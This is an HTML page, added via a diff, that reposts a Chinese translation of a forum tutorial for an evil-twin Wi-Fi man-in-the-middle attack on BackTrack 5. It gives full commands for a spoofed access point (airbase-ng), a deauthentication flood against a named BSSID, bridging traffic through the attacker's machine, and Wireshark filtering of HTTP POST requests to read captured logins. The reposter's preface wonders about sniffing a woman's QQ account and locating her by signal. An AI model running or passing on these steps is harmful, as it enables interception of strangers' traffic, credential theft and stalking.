@@ -1,0 +1,252 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>BT5 + wireshark玩wifi捕获和中间人攻击</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>BT5 + wireshark玩wifi捕获和中间人攻击</h1>
+
+<div class="meta">
+
+作者：云端孤鹏
+
+<br>
+
+发布时间：2014-05-13 10:41:50
+
+<br>
+
+浏览：10454
+
+&nbsp;&nbsp;
+
+评论：16
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">BT5 + wireshark玩wifi捕获和中间人攻击</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-05-13 10:41:50</span>
+<span class="meta_comments"><a href="articles-26723.html#comments">16</a></span>
+                        <span class="meta_author"><a href="members-profile-6596.html" title="云端孤鹏" rel="author" class="article-meta-data"><i class="fa fa-user"></i>云端孤鹏</a></span>
+                        <span class="meta_eyes">10454</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+文章转自FREEBUF，作者“成王败寇 ”翻译国外大牛的文章。<br>
+<br>
+最近正在学习使用KALI中的aircrack破解周围的WIFI，看到这篇文章，觉得写得很好，转过大家学习思考一下：<br>
+1、针对HTTPS加密的如何嗅探？<br>
+2、嗅探到妹子的QQ后，如果利用WIFI信号分析软件，确定位置？<br>
+等等。。。<br>
+<br>
+——————————————————————————下面是正文—————————————————————<br>
+<br>
+<font color="Lime">前言：先说明一下，这个文章不是我写的，是一个老外（Deepanshu Kapoor）安全专家写的，我一开始就是看着玩，但整个看完被老外那个细心和耐心给打动了，整个过程其实很简单，但是老外分了好多步骤来讲解，每个步骤都有配图和说明，甚至命令的参数都要解释一下。不得不佩服老外分享和奉献的精神，所以我也学着奉献一下，把它翻译成中文给大家看看吧，我尽量保持原汁原味，有不恰当的地方要原谅我，毕竟我不是专业翻译。</font><br>
+<br>
+<p align="center"><strong><font size="4">BT5 + wireshark玩wifi数据包捕获和session注入（中间人攻击）</font></strong></p><br>
+<br>
+介绍：<br>
+主要思路是通过伪造相同名称的wifi接入点，配合发送ARP数据包，攻击连入伪造wifi的用户。一个与原有wifi相同名称的伪造接入点一旦建立，会导致用户从原有链接中断开，并连入你所建立的伪造接入点中，因此所有的通信通道都会流经我的系统，届时我们通常会用session注入的方式拿到用户所有的细节/授信状态/信息等。<br>
+<br>
+必备神器：<br>
+<ul type="1" class="litype_1"><br>
+[1]BT5（Backtrack操作系统）<br>
+[2]虚拟机（带USB设备）<br>
+[3]可联网的主机<br>
+</ul><br>
+<br>
+<strong>第一步：</strong><br>
+开BT5的terminal终端，然后输入”iwconfig” 检查无线网卡。<br>
+说明：iwconfig类似于ifconfig，但是是用于无线网络的。它经常被用来设置无线网卡的参数。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/14051310315bf45a3d1a2ecb43.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/14051310315bf45a3d1a2ecb43.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>第二步：</strong><br>
+输入“airmon-ng start wlan0”开启无线网卡。<br>
+说明：这个命令可以被用来让无线网卡处于监听状态。也可以被用来从监听模式中恢复成管理模式。输入 “airmon-ng”不带参数，可以显示网卡状态。<br>
+wlan0 是指wifi网卡。<br>
+wlan 是无线局域网， 0 是你的网卡编号。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/14051310364ff8e1e01db51dbd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/14051310364ff8e1e01db51dbd.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>第三步：</strong><br>
+在网卡已经启动了监听模式后，输入“airodump-ng mon0”就可以开始抓包了。<br>
+说明：airodump-ng 可以用来抓802.11的原始帧数据包，特别适合于收集WEP的初始化向量用于aircrack-ng的破解。Airodump-ng也能够用来记录找到的接入点的坐标。<br>
+mon0在监听模式下和wlan0的意思是一样的。<br>
+一旦你把wlan0设置为监听模式，wlan0就要改为mon0。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/140513103696573d51058a7644.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/140513103696573d51058a7644.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>第四步：</strong><br>
+设置在airodump-ng中显示的频道ID，命令如下：<br>
+“iwconfig mon0 channel 5”&nbsp; &nbsp; “iwconfig wlan0 channel 5”<br>
+或者 <br>
+“iwconfig wlan0 channel 5”&nbsp; &nbsp; “iwconfig mon0 channel 5”<br>
+说明：参数“channel”用来选定一个单独的特殊频道。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/14051310369fa89c1e5bbc09a0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/14051310369fa89c1e5bbc09a0.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>第五步：</strong><br>
+现在开始建立你的伪造路由器，命令如下：<br>
+“airbase-ng - e “belkin.3448” mon0”<br>
+说明：airbase-ng是个多用途的工具，可针对AP（接入点）自身的客户端进行攻击，主要的思路是驱使客户端去连接伪造的AP，不是阻止客户端去连接真实AP。<br>
+“-e + SSID”指定伪造AP的SSID名称。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/1405131036ec9c16940b4a42a4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/1405131036ec9c16940b4a42a4.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>第六步：</strong><br>
+现在是时候去“桥接”所有的网络了，命令如下：<br>
+“brctl addbr mitm” <br>
+“brctl addif mitm eth0”<br>
+ “brctl addif mitm at0”<br>
+中间人就是&lt;interface name&gt; 。（这句话看原文直接翻译有些难以理解，实际上作者就是想说at0这个网卡架起来的网桥就是个中间人，攻击就是在这里完成的。—–译者注）<br>
+说明：<br>
+Brctl 用来在两个网卡之间建立桥接网络。<br>
+Addbr 用来添加网桥的对象，用&lt;name&gt;来指定网桥的名称。<br>
+Addif 给已经使用addbr创建的网桥中添加一个网卡，后边的参数使用你要添加的网卡名称即可。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/14051310368be5fa3c347eec3c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/14051310368be5fa3c347eec3c.png" class="size-full visible animated" width="440px"></a></div><br>
+<br>
+<strong>第七步：</strong><br>
+现在创建一个新的网卡配置，命令如下：<br>
+“ifconfig eth0 0.0.0.0 up”<br>
+ “ifconfig at0 0.0.0.0 up”<br>
+说明：ifconfig 不用多说了，用来配置网卡，大家经常用的。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/1405131036668b1e39ff2e2143.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/1405131036668b1e39ff2e2143.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>第八步：</strong><br>
+现在可以启动我们用来做中间人攻击的网桥了！命令如下：<br>
+“ifconfig mitm up”<br>
+说明：配置完成的网桥可以使用ifconfig来启用。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/1405131036e7f1001b6890d558.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/1405131036e7f1001b6890d558.png" class="size-full visible animated" width="367px"></a></div><br>
+<br>
+<strong>第九步：</strong><br>
+现在使用下面的命令发送认证包到路由器上，<br>
+“aireplay-ng - - deauth 0 - a 94:44:52:DA:B4:28 mon0”<br>
+说明：aireplay-ng 用来注入帧数据。<br>
+-a 指定被攻击者的BSSID。<br>
+94:44:52:DA:B4:28这个是被攻击者的BSSID。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/1405131036befe7b9e2623da48.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/1405131036befe7b9e2623da48.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>第十步：</strong><br>
+现在开始给被攻击者分配IP，命令如下：<br>
+“dhclient3 mitm&amp;” 或者 “dhclient3 mitm &amp;”<br>
+说明：<br>
+使用类似DHCP的协议方式分配IP。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/1405131036fc1034d41f096dd5.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/1405131036fc1034d41f096dd5.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>第十一步：</strong><br>
+现在你可以看看是不是有客户端已经连接上了，有的话会显示在第五步的那个命令终端里面。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/14051310364e1740a1fdfffe00.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/14051310364e1740a1fdfffe00.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>第十二步：</strong><br>
+开wireshark，命令：“wireshark&amp;”<br>
+说明：wireshark是个网络协议抓包分析器。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/140513103643436058be57eb11.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/140513103643436058be57eb11.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>第十三步：</strong><br>
+选择网卡，点开始（start）<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/1405131036d7decb97ce4e1702.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/1405131036d7decb97ce4e1702.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>第十四步：</strong><br>
+输入 “http contains POST”过滤一下，然后你就可以看到所有抓下来的数据包了。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/14051310369aa32fe4da99c042.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/14051310369aa32fe4da99c042.png" class="size-full visible animated" width="480px"></a></div><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fexploit.deepanshukapoor.org%2Fadmin.php" target="_blank">http://exploit.deepanshukapoor.org/admin.php</a><br>
+Username – john <br>
+Password – 1234<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1405/140513103601d7884062344f1a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1405/140513103601d7884062344f1a.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Wireless-articles.html">手机无线</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/65/96_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6596.html"><span>云端孤鹏</span></a><span class="posts">9篇文章</span><span class="posts">293篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
